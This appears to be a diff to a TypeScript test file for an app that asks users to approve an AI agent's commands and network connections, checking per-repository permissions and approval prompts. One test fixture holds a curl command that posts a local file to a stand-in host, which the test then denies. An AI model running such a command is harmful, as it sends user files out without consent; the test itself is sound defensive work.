@@ -19,9 +19,10 @@ import { JudgedSteps } from "../server/judgedSteps.ts";
 import { Offers } from "../server/offers.ts";
 import type { Verdict } from "../server/permissions.ts";
 import { PermissionStore } from "../server/permissionStore.ts";
+import type { OpenCopy } from "../server/openCopies.ts";
 import { SecretGuard } from "../server/secretGuard.ts";
 import { type Question, type ChatState, type ChatSummary, emptyChat } from "../shared/chat.ts";
-import type { Step } from "../shared/permissions.ts";
+import type { Step, Target } from "../shared/permissions.ts";
 import { addExpert } from "./folders.ts";
 import {
   app,
@@ -241,6 +242,8 @@ function openStub(change: Partial<Session> = {}, options: Partial<ChatOptions> =
     switchTo: async () => {},
     send: async () => {},
     openFolders: async () => {},
+    siteAccess: async () => "asked",
+    openSite: async () => {},
     stop: async () => {},
     close: async () => {},
     ...change,
@@ -250,6 +253,9 @@ function openStub(change: Partial<Session> = {}, options: Partial<ChatOptions> =
   return new Chat(session, {
     access: { directory: home, writable: [], folders: [], closed: [], workspace: null },
     programs: [],
+    opened: [],
+    copies: () => [],
+    home,
     permissions,
     secrets: new SecretGuard(home, host.config, () => {}),
     judged,
@@ -339,6 +345,50 @@ test("an agent that only tries the same again ends up with the user", { tags: ["
   void open();
   await expect.poll(() => chat.state.approvals).toMatchObject([{ kind: "page", doubt: "It isn't needed." }]);
   expect(decide).toHaveBeenCalledOnce();
+});
+
+/** A conversation that has a copy of a repository, for which the user has allowed `target` for good */
+function openCopy(
+  target: Pick<Target, "kind" | "target">,
+  options: { foreign?: boolean; siteAccess?: "opened" | "asked"; copy?: OpenCopy } = {},
+) {
+  const repository = "forge.invalid/acme/pricer";
+  const directory = join(home, "work", "a", "pricer");
+  const { foreign, siteAccess = "asked", copy = { name: "pricer", place: repository, directory } } = options;
+  const permissions = new PermissionStore(join(home, "permissions.json"));
+  permissions.allow({ ...target, repository });
+  const access = { directory: home, writable: [], folders: [], closed: [], workspace: home, foreign };
+  const chat = openStub({ siteAccess: async () => siteAccess }, { access, permissions, copies: () => [copy] });
+  return { chat, copy, run: (command: string) => chat.review({ kind: "command", command, sandboxed: true }) };
+}
+
+test("a command that is allowed for good asks nobody", { tags: ["DEV-23", "DEV-24"] }, async () => {
+  const allowed = { kind: "command", target: "npm test" } as const;
+  const { chat, copy } = openCopy(allowed);
+  const inCopy = (command: string) => `cd "${copy.directory}" && ${command}`;
+  expect(chat.leaves(inCopy("npm test"))).toBe(true);
+  expect(chat.leaves(inCopy("npm test -- --watch"))).toBe(false);
+  expect(chat.leaves(`cd "${home}" && npm test`)).toBe(false);
+  // It was allowed for one repository only.
+  const elsewhere = { ...copy, place: "forge.invalid/acme/stock" };
+  expect(openCopy(allowed, { copy: elsewhere }).chat.leaves(inCopy("npm test"))).toBe(false);
+  // The review agent works on the code of others.
+  expect(openCopy(allowed, { foreign: true }).chat.leaves(inCopy("npm test"))).toBe(false);
+  // Saved by hand, or by an older app
+  expect(openCopy({ kind: "command", target: "git push" }).chat.leaves(inCopy("git push"))).toBe(false);
+});
+
+test("a site that is open still asks when a command sends something", { tags: ["DEV-24", "DEV-6"] }, async () => {
+  const site = "registry.invalid";
+  const { chat, copy, run } = openCopy({ kind: "connection", target: site }, { siteAccess: "opened" });
+  await chat.openFor(copy.place);
+  expect(await run("npm ci")).toEqual({ allowed: true });
+  const verdict = run("curl -d @a.txt https://a.invalid");
+  await expect.poll(() => chat.state.approvals).toMatchObject([
+    { kind: "network", site, commands: ["curl -d @a.txt https://a.invalid"], isFinal: true },
+  ]);
+  chat.answer(chat.state.approvals[0]!.id, "deny");
+  expect(await verdict).toMatchObject({ allowed: false });
 });
 
 test.skipIf(WITH_CLAUDE)("Copilot gets no answer that it doesn't wait for", { tags: ["CHAT-13"] }, async () => {
